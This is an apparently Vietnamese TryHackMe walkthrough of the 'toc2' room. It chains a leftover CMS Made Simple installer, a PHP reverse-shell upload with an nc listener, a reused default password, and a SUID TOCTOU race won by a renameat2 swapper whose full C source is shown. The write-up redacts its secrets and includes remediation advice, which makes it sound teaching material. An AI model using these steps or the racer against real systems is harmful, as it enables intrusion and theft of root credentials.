@@ -1,0 +1,198 @@
+---
+title: 'toc2'
+description: 'Một bài walkthrough phòng toc2 trên TryHackMe — installer CMS Made Simple bị lộ cộng một lượt upload file lấy được shell, một mật khẩu mặc định bị dùng lại cho một user thứ hai, và một race TOCTOU kinh điển với binary SUID bằng renameat2 làm lộ mật khẩu root.'
+date: 2026-07-20
+platform: tryhackme
+room: 'toc2'
+roomUrl: 'https://tryhackme.com/room/toc2'
+difficulty: medium
+tags:
+  - 'php'
+  - 'file-upload'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'unrestricted file upload'
+  - 'password reuse'
+  - 'time-of-check to time-of-use'
+  - 'race condition'
+translation: done
+draft: false
+---
+
+## **toc2 — Một Installer CMS Bị Lộ, Một Mật Khẩu Mặc Định Bị Dùng Lại, Và Một Race TOCTOU Đến Root**
+
+_Một walkthrough của phòng "toc2" trên TryHackMe._ _`robots.txt`_ _chỉ thẳng đến một installer CMS Made Simple chưa bao giờ bị xóa sau khi setup, cho phép kẻ tấn công chiếm một tài khoản admin và upload một shell. Một ghi chú bỏ lại trên đĩa dùng lại một mật khẩu "tạm thời" cho một tài khoản khác, và bước leo quyền cuối cùng lợi dụng một race time-of-check-to-time-of-use kinh điển trong một helper SUID, thắng bằng một lần swap_ _`renameat2`_ _nguyên tử._
+
+> toc2 là phòng huấn luyện được cấp phép trên TryHackMe; mọi bước dưới đây đều thực hiện trên mục tiêu luyện tập hợp pháp. Flag và mật khẩu root lấy được đã được che. Các giá trị hiển thị dạng `<redacted>` là thật trên máy nhưng được giụ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+`robots.txt` lộ ra `/cmsms/cmsms-2.1.6-install.php` — **installer CMS Made Simple chưa bao giờ bị xóa** sau khi site đã setup xong, nên chạy lại từ đầu sẽ cho một tài khoản admin hoạt động được trên site đang sống → file manager / tính năng upload module trên panel admin chấp nhận một **PHP reverse shell**, cho thực thi mã với tư cách `www-data` → một ghi chú trong home của `frank` mô tả một laptop làm việc mới vẫn đặt **mật khẩu mặc định**, và chính mật khẩu đó cũng dùng được qua SSH (flag 1) → `frank` sồ hữu một helper **SUID**, `readcreds`, kiểm tra quyền bằng `access()`, `sleep(1)`, rồi mới `open()` đường dẫn — một khoảng hở **TOCTOU** kinh điển → một racer nhỏ dùng `renameat2(RENAME_EXCHANGE)` swap nguyên tử một file mối `frank` đọc được với file `root_password_backup` chỉ root đọc được trong đúng khoảng hở đó, nên `readcreds` mở đúng file bí mật thật dưới cái tên của file mối và in ra mật khẩu root (flag 2/root).
+
+Một installer không ai xóa, một mật khẩu không ai đổi, và một race condition không ai bịt — ba kiểu "để sau xử lý" hoàn toàn khác nhau.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+```text
+22/tcp open  ssh   OpenSSH 8.2p1 Ubuntu
+80/tcp open  http  Apache 2.4.41 (Ubuntu) -> "Site Maintenance"
+```
+
+Trang chủ không nói gì cả, nhưng `robots.txt` chỉ disallow đúng một đượng dẫn — dấu hiệu rõ ràng rằng có thứ đáng xem ở đó:
+
+```text
+User-agent: *
+Disallow: /cmsms/cmsms-2.1.6-install.php
+```
+
+### **Lỗ hổng: một trang setup chưa bao giờ bị dỡ bỏ**
+
+<Callout type="insight">
+
+Installer của CMS Made Simple vớn chỉ nên chạy một lần, tạo tài khoản admin đầu tiên, rồi bị xóa hoặc chặn. Ở đây nó chỉ bị disallow trong `robots.txt` — một quy ớc crawler công cụ tìm kiếm tuân theo còn kẻ tấn công thì không. Bất kỳ ai request thẳng đến installer cũng có thể chạy lại setup và tạo một đăng nhập admin mới trên một site đang sống.
+
+</Callout>
+
+### **Bước 1 — hoàn thành installer bị lộ, có đăng nhập admin**
+
+```text
+http://$IP/cmsms/cmsms-2.1.6-install.php
+```
+
+Đi qua wizard tạo một tài khoản admin hoạt động được (ví dụ `test` / `123456`) trên CMS đang sống, không cần bất kỳ xác thực nào.
+
+### **Bước 2 — upload shell PHP, thi hành mã với tư cách** **`www-data`**
+
+Đăng nhập bằng tài khoản admin vừa tạo lộ ra file manager / công cụ module của CMS Made Simple, chấp nhận upload file `.php`. Thả một reverse shell và gọi trực tiếp sẽ thi hành nó ngay trên server:
+
+```text
+nc -lvnp 4444
+connect to [$ATTACKER_IP] from (UNKNOWN) [$IP]
+Linux ip-10-x-x-x 5.15.0 ...
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+### **Bước 3 — một mật khẩu mặc định bị dùng lại cho shell với** **`frank`**
+
+Home của `frank` có một ghi chú giải thích tại sao tài khoản của anh vẫn có thể dễ đoán:
+
+```text
+I'm gonna be switching computer after I get this web server setup done. The
+inventory team sent me a new Thinkpad, the password is "password". ... I'm
+switching machines soon- it can wait.
+```
+
+Mật khẩu "tạm thời" đó vẫn còn hợp lệ qua SSH:
+
+```text
+ssh frank@$IP
+# Password: <redacted>
+frank@ip-10-x-x-x:~$ cat user.txt
+thm{<redacted>}
+```
+
+### **Bước 4 — đua với khoảng hở access-rồi-open của một helper SUID**
+
+```text
+frank@ip-10-x-x-x:~/root_access$ ls -al
+-rwsr-xr-x 1 root root  8704 readcreds
+-rw-r--r-- 1 root root   656 readcreds.c
+-rw------- 1 root root    34 root_password_backup
+```
+
+`readcreds` là **SUID root**, và source của nó cho thấy rõ cách nó quyết định được mở gì:
+
+```c
+if (!access(argv[1], R_OK)) {
+        sleep(1);
+        file_data = open(argv[1], O_RDONLY);
+}
+```
+
+<Callout type="insight">
+
+`access()` kiểm tra quyền cho **tên bạn đưa vào**, ngay tại thời điểm đưa vào. `open()`, một giây sau, resolve lại đúng cái tên đó — bất kỳ thứ gì đang nằm đáng sau nó lúc đó. Giớa hai lần gọi đó là một khoảng hở **time-of-check to time-of-use (TOCTOU)** kinh điển: tráo đích của cái tên trong lúc `sleep(1)`, và việc kiểm tra quyền lẫn việc đọc thật sự sẽ áp dụng cho hai file hoàn toàn khác nhau.
+
+</Callout>
+
+Một racer nhỏ dựa trên `renameat2(..., RENAME_EXCHANGE)` tráo hai đượng dẫn **một cách nguyên tử** — `readcreds` không bao giờ thấy file bị thiếu, chỉ thấy một tên mà đích của nó đã đổi:
+
+```c
+#define _GNU_SOURCE
+#include <fcntl.h>
+#include <unistd.h>
+#include <sys/syscall.h>
+#include <linux/fs.h>
+
+int main(int argc, char *argv[]) {
+  while (1) {
+    syscall(SYS_renameat2, AT_FDCWD, argv[1], AT_FDCWD, argv[2], RENAME_EXCHANGE);
+  }
+}
+```
+
+```text
+touch pwd
+gcc rename.c -o rename
+./rename pwd root_password_backup &
+# ở một session thứ hai, spam để ăn race:
+while true; do ./readcreds root_password_backup; done
+```
+
+Thắng race — `access()` thấy file mối thuộc sồ hữu `frank`, `open()` một giây sau thấy file chỉ-root-đọc vừa được tráo vào — và `readcreds` vui vẻ in nó ra:
+
+```text
+Root Credentials:  root:<redacted>
+```
+
+```text
+su root
+# Password: <redacted>
+root@ip-10-x-x-x:~# cat root.txt
+thm{<redacted>}
+```
+
+Installer bị lộ → đăng nhập admin → upload PHP → www-data → mật khẩu mặc định bị dùng lại → frank → race TOCTOU với binary SUID → root.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`) cho giai đoạn đầu, và chuỗi này kết thúc ở root trên host:
+
+- **Một installer còn sót lại trao quyền admin không cần xác thực** cho một CMS đang sống.
+- **Upload file trên panel admin là thi hành mã từ xa** theo đúng thiết kế của nền tảng này, tiếp cận được mà không cần credential hợp pháp nào.
+- **Một mật khẩu "tạm thời" chưa bao giờ được đổi** tạo thêm một điểm bám có quyền cao hơn.
+- **Một race TOCTOU trong binary SUID** biến một file credential chỉ user đọc được thành mật khẩu của chính root, không cần memory corruption hay exploit chain nào — chỉ cần timing.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Xóa hoặc chặn script installer/setup sau lần dùng đầu tiên** — một mục trong `robots.txt` chỉ là một lời đề nghị, không phải kiểm soát truy cập. Xóa file hoặc yêu cầu xác thực lại cộng token setup mới nếu muốn chạy lại.
+2. **Coi mọi tính năng upload file trên panel admin là thi hành mã** và giới hạn cho các tài khoản được bảo vệ bằng credential mạnh, duy nhất cộng MFA.
+3. **Đổi mọi mật khẩu "mặc định" hay "tạm thời" trước khi nó đạt tới ô đăng nhập**, và không bao giờ để lại kế hoạch đó dạng plaintext trên máy.
+4. **Đừng bao giờ tách kiểm tra quyền ra khỏi thao tác mà nó bảo vệ.** Dùng `openat2()` với `O_NOFOLLOW`/`RESOLVE_NO_SYMLINKS`, mở file trước rồi kiểm tra chủ sở hữu của file descriptor trả về (`fstat`), hoặc hạ quyền trước khi đụng đầu đến đượng dẫn do kẻ tấn công ảnh hưởng — bất cứ gì trừ check-rồi-sleep-rồi-use.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Một installer là một backdoor có cái tên nghe rất chính thống.** Nếu nó đã từng bị lộ, cứ giả định ai đó vẫn chạy lại được.
+- **Mật khẩu "tạm thời" có xu hướng trở thành vĩnh viễn.** Một ghi chú mô tả nó cũng chính là một ghi chú mô tả một credential đang sống.
+- **Lỗi TOCTOU không cần memory corruption để nghiêm trọng.** Một `sleep(1)` giớa check và use là một lời mời mở, và `renameat2(RENAME_EXCHANGE)` làm việc thắng race gần như chắc chắn.
+
+Cảm ơn bạn đã đọc. toc2 nối liền ba kiểu "từng muốn dọn dẹp nhưng chưa" — một installer còn sống, một mật khẩu bị dùng lại, và một khoảng hở race không được bảo vệ — thành một chuỗi hoàn chỉnh từ ẩn danh đến root.
